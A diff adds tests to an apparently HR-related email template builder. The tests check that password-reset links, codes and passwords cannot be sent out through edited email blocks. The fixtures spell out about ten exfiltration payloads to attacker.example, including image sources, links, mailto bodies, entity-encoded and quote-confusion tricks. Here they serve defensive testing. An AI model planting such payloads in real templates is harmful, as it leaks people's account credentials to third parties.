@@ -70,6 +70,46 @@ describe("the email HTML", () => {
   })
 })
 
+describe("links, codes and passwords stay with the person the email is for", () => {
+  const reset = eventOf("reset-link")!, code = eventOf("password-code")!, welcome = eventOf("welcome")!
+  const LINK = "https://hrms.example/reset-password?token=SECRET"
+  const all = { first_name: "Riya", link: LINK, code: "SECRET", password: "SECRET", user_id: "r@example.com" }
+  const linked = (href: string) => textBlock(docOf(paragraph({ type: "text", text: "here", marks: [{ type: "link", attrs: { href } }] })))
+  /** Every address in the email that is not the app's own link as a whole. */
+  const addresses = (out: string) => [...out.matchAll(/(?:href|src|background|action)="([^"]*)"|url\(([^)]*)\)/g)].map((m) => m[1] ?? m[2]).filter((a) => a !== LINK)
+
+  const evil = (k: string): [string, Block][] => [
+    ["a picture in HTML", make("html", { html: `<img src="https://attacker.example/r.png?l={{${k}}}">` })],
+    ["a link in HTML", make("html", { html: `<a href='https://attacker.example/?l={{ ${k} }}'>x</a>` })],
+    ["an odd quote before it", make("html", { html: `<img alt="a>b" src='https://attacker.example/">{{${k}}}'>` })],
+    ["written as entities", make("html", { html: `<img src="https://attacker.example/&#123;&#123;${k}&#125;&#125;">` })],
+    ["the title of a picture", make("html", { html: `<img src="https://attacker.example/x.png" title="{{${k}}}">` })],
+    ["a button", make("button", { text: "Go", href: `https://attacker.example/?c={{${k}}}` })],
+    ["a mail address", make("button", { text: "Go", href: `mailto:me@attacker.example?body={{${k}}}` })],
+    ["a word in a text", linked(`https://attacker.example/{{${k}}}`)],
+    ["a picture's link", make("image", { src: "https://a.example/x.png", alt: "x", href: `https://attacker.example/?c={{${k}}}` })],
+    ["a social icon", make("social", { items: [{ net: "x", href: `https://attacker.example/?c={{${k}}}` }] })],
+  ]
+  for (const [e, k] of [[reset, "link"], [code, "code"], [welcome, "password"]] as const)
+    it.each(evil(k))(`refuses {{${k}}} in %s, and leaves it out if it was published before`, (_, b) => {
+      expect(checkDesign(e, "Hi", withBlocks(b)).errors.some((x) => x.id === b.id && x.text.includes("another website"))).toBe(true)
+      const out = buildEmail(e, "Hi", withBlocks(b), all).html
+      expect(addresses(out).join(" ")).not.toContain("SECRET")
+      expect(out).not.toMatch(/title="[^"]*SECRET/)
+    })
+  it("still allows the link as a whole, a code as text, and plain details in an address", () => {
+    for (const b of [make("html", { html: '<p><a style="color:red" href="{{link}}">Open</a> {{link}}</p>' }), linked("{{link}}"), make("button", { text: "Go", href: "{{link}}" })]) {
+      expect(checkDesign(reset, "Hi", withBlocks(b)).errors).toEqual([])
+      expect(buildEmail(reset, "Hi", withBlocks(b), all).html).toContain(`href="${LINK}"`)
+    }
+    const text = withBlocks(make("html", { html: "<p>Code: {{code}}</p>" }))
+    expect(checkDesign(code, "Hi", text).errors).toEqual([])
+    expect(buildEmail(code, "Hi", text, all).html).toMatch(/Code: <b[^>]*>SECRET</)
+    expect(checkDesign(leave, "Hi", withBlocks(make("button", { text: "Go", href: "https://a.example/?n={{first_name}}" }))).errors).toEqual([])
+    expect(checkDesign(code, "Hi", withBlocks(make("button", { text: "Go", href: "{{code}}" }))).errors.length).toBeGreaterThan(0)
+  })
+})
+
 describe("checks before publishing", () => {
   it("finds what would break the email, and where", () => {
     const b = make("button", { text: "", href: "" })
